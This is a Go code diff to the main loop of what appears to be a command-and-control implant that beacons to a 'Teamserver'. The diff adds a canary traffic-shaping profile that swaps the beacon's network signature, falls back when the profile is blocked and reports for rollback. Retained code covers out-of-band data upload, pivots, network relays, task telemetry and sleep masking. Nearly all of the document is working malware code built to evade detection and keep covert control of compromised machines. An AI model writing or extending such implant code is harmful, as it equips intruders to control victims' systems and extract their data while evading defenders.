@@ -166,63 +166,121 @@ func run(ctx context.Context, c *implantClient, logger *slog.Logger) error {
 				"server_key_epoch", c.serverKeyEpoch)
 		}
 
-		outFrames := pivots.DrainOutbound(32, 256<<10)
-		outFrames = append(outFrames, l3Relays.DrainOutbound(32, 256<<10)...)
-		blobOut.UploadOOB(ctx, c.http)
-		blobControls, blobFrames := blobOut.Collect()
-		controls := pendingControls
-		if len(blobControls) > 0 {
-			controls = make([]*pb.ControlMessage, 0, len(pendingControls)+len(blobControls))
-			controls = append(controls, pendingControls...)
-			controls = append(controls, blobControls...)
-		}
-		outFrames = append(outFrames, blobFrames...)
-		telemetryDue := nextTelemetryAt.IsZero() || !time.Now().Before(nextTelemetryAt)
-		if telemetryDue {
-			running, queued := rt.Snapshot()
-			tf, terr := buildTelemetryFrame(telemetrySnapshot{
-				UptimeSec: int64(time.Since(statsStart).Seconds()), SleepSec: c.sleepSec,
-				JitterPct: c.jitterPct, KeyEpoch: c.epoch, PollCount: pollCount,
-				TasksCompleted: completedTasks, TasksFailed: failedTasks,
-				TasksRunning: running, TasksQueued: queued, BlobPending: blobOut.Pending(),
-				PivotsActive: pivots.Active(), TrafficBlobKbps: c.blobKbps,
-				TrafficTasksMin: c.tasksPerMin, InteractiveBoost: rt.InteractiveBoosted(),
-			})
-			if terr != nil {
-				logger.Warn("telemetry frame encode failed", "err", terr)
-			} else {
-				outFrames = append(outFrames, tf)
+		var resp *pb.FrameBundle
+		probePoll := false
+		telemetryDue := false
+		probeDue := c.probeDue && c.stagedShaping != nil && !c.candidateActive
+		if probeDue {
+			// Step 3 canary probe: switch to the staged candidate shaping
+			// profile for one minimal poll and report success/failure. On
+			// failure restore the baseline immediately; the queued failure
+			// report rides the next baseline poll and drives auto-rollback.
+			c.probeDue = false
+			if c.activateStagedProfile() {
+				c.stagedShaping.attempts++
+				probeBundle, berr := buildPollBundle(c, nil, nil, nil)
+				if berr != nil {
+					pendingControls = append(pendingControls, c.finishProbeFailure(0, berr.Error(), "E_PROFILE_BLOCKED"))
+					logger.Warn("shaping canary probe encode failed; restored baseline", "err", berr)
+				} else {
+					probeResp, probeStatus, probeErr := c.pollProbe(ctx, probeBundle)
+					if probeErr != nil {
+						report := c.finishProbeFailure(probeStatus, probeErr.Error(), "E_PROFILE_BLOCKED")
+						pendingControls = append(pendingControls, report)
+						logger.Warn("shaping canary probe failed; restored baseline", "status", probeStatus, "err", probeErr)
+						if ctx.Err() != nil {
+							return nil
+						}
+						if !sleepCtx(ctx, 150*time.Millisecond) {
+							return nil
+						}
+						continue
+					}
+					resp = probeResp
+					probePoll = true
+					pendingControls = append(pendingControls, c.probeReportForStaged(true, probeStatus, "", ""))
+					logger.Info("shaping canary probe succeeded", "profile", c.stagedShaping.profileID,
+						"version", c.stagedShaping.version, "attempt", c.stagedShaping.attempts)
+				}
 			}
 		}
-		bundle, err := buildPollBundle(c, pending, controls, outFrames)
-		if err != nil {
-			return err
-		}
-		resp, err := c.poll(ctx, bundle)
-		if errors.Is(err, errTransportLost) {
-			logger.Warn("transport lost; re-handshaking")
-			pivots.CloseAll()
-			l3Relays.CloseAll()
-			rt.AbortAll()
-			blobOut.OnTransportLost()
-			c.resetTransport()
-			continue
-		}
-		if err != nil {
-			if ctx.Err() != nil {
-				return nil
+		if !probePoll {
+			outFrames := pivots.DrainOutbound(32, 256<<10)
+			outFrames = append(outFrames, l3Relays.DrainOutbound(32, 256<<10)...)
+			blobOut.UploadOOB(ctx, c.http)
+			blobControls, blobFrames := blobOut.Collect()
+			controls := pendingControls
+			if len(blobControls) > 0 {
+				controls = make([]*pb.ControlMessage, 0, len(pendingControls)+len(blobControls))
+				controls = append(controls, pendingControls...)
+				controls = append(controls, blobControls...)
 			}
-			logger.Warn("poll failed", "err", err)
-			if !sleepCtx(ctx, time.Second) {
-				return nil
+			outFrames = append(outFrames, blobFrames...)
+			telemetryDue = nextTelemetryAt.IsZero() || !time.Now().Before(nextTelemetryAt)
+			if telemetryDue {
+				running, queued := rt.Snapshot()
+				tf, terr := buildTelemetryFrame(telemetrySnapshot{
+					UptimeSec: int64(time.Since(statsStart).Seconds()), SleepSec: c.sleepSec,
+					JitterPct: c.jitterPct, KeyEpoch: c.epoch, PollCount: pollCount,
+					TasksCompleted: completedTasks, TasksFailed: failedTasks,
+					TasksRunning: running, TasksQueued: queued, BlobPending: blobOut.Pending(),
+					PivotsActive: pivots.Active(), TrafficBlobKbps: c.blobKbps,
+					TrafficTasksMin: c.tasksPerMin, InteractiveBoost: rt.InteractiveBoosted() || pivots.PTYActive() > 0,
+				})
+				if terr != nil {
+					logger.Warn("telemetry frame encode failed", "err", terr)
+				} else {
+					outFrames = append(outFrames, tf)
+				}
 			}
-			continue
-		}
-		pending = nil
-		pendingControls = nil
-		pollCount++
-		if telemetryDue {
-			nextTelemetryAt = time.Now().Add(telemetryInterval)
+			bundle, berr := buildPollBundle(c, pending, controls, outFrames)
+			if berr != nil {
+				return berr
+			}
+			pollResp, err := c.poll(ctx, bundle)
+			if err != nil {
+				if c.candidateActive {
+					// A candidate-shaped poll failed after a successful probe
+					// (for example the Teamserver rolled back or the path was
+					// blocked mid-rollout): restore the baseline and report.
+					report := c.finishProbeFailure(0, err.Error(), "E_PROFILE_BLOCKED")
+					pendingControls = append(pendingControls, report)
+					logger.Warn("candidate shaping poll failed; restored baseline", "err", err)
+					if ctx.Err() != nil {
+						return nil
+					}
+					if !sleepCtx(ctx, 150*time.Millisecond) {
+						return nil
+					}
+					continue
+				}
+				if errors.Is(err, errTransportLost) {
+					logger.Warn("transport lost; re-handshaking")
+					pivots.CloseAll()
+					l3Relays.CloseAll()
+					rt.AbortAll()
+					blobOut.OnTransportLost()
+					c.resetTransport()
+					continue
+				}
+				if ctx.Err() != nil {
+					return nil
+				}
+				logger.Warn("poll failed", "err", err)
+				if !sleepCtx(ctx, time.Second) {
+					return nil
+				}
+				continue
+			}
+			resp = pollResp
+			pending = nil
+			pendingControls = nil
+			pollCount++
+			if telemetryDue {
+				nextTelemetryAt = time.Now().Add(telemetryInterval)
+			}
+		} else {
+			pollCount++
 		}
 		drainCompleted()
 
@@ -231,6 +289,12 @@ func run(ctx context.Context, c *implantClient, logger *slog.Logger) error {
 				var cm pb.ControlMessage
 				if err := proto.Unmarshal(frame.GetPayload(), &cm); err != nil {
 					logger.Warn("bad control frame", "err", err)
+					continue
+				}
+				if dir := cm.GetShapingDirective(); dir != nil {
+					if report := c.applyShapingDirective(dir, logger); report != nil {
+						pendingControls = append(pendingControls, report)
+					}
 					continue
 				}
 				if ack := cm.GetBlobInitAck(); ack != nil && ack.GetOobEndpoint() != "" {
@@ -326,9 +390,26 @@ func run(ctx context.Context, c *implantClient, logger *slog.Logger) error {
 			}
 		}
 		drainCompleted()
+		if c.probeRetryAfterReport && c.stagedShaping != nil && !c.candidateActive {
+			c.probeRetryAfterReport = false
+			if c.stagedShaping.attempts < c.stagedShaping.maxFailures {
+				c.probeDue = true
+			}
+		}
 
 		if len(pending) > 0 || len(pendingControls) > 0 || blobOut.Pending() || pivots.Active() > 0 || pivots.Pending() || l3Relays.Busy() {
 			if !sleepCtxOrWake(ctx, rt.Wake(), 50*time.Millisecond) {
+				return nil
+			}
+		} else if c.probeDue || c.probeRetryAfterReport {
+			if !sleepCtxOrWake(ctx, rt.Wake(), 25*time.Millisecond) {
+				return nil
+			}
+		} else if (c.candidateActive || c.stagedShaping != nil) &&
+			(c.rolloutDeadline.IsZero() || time.Now().Before(c.rolloutDeadline.Add(10*time.Second))) {
+			// Wait briefly for the Teamserver commit/rollback decision while a
+			// canary candidate is active instead of entering a long idle sleep.
+			if !sleepCtxOrWake(ctx, rt.Wake(), 250*time.Millisecond) {
 				return nil
 			}
 		} else if rt.Active() {
@@ -348,7 +429,7 @@ func run(ctx context.Context, c *implantClient, logger *slog.Logger) error {
 			if maskErr != nil {
 				logger.Warn("sleep mask seal failed", "err", maskErr)
 			}
-			slept := profileSleep(ctx, rt.Wake(), sleepDur)
+			slept := profileSleepWithGuard(ctx, rt.Wake(), sleepDur, guard, ring)
 			if guard != nil {
 				if restoreErr := guard.Restore(c, ring); restoreErr != nil {
 					logger.Error("sleep mask restore failed", "err", restoreErr)
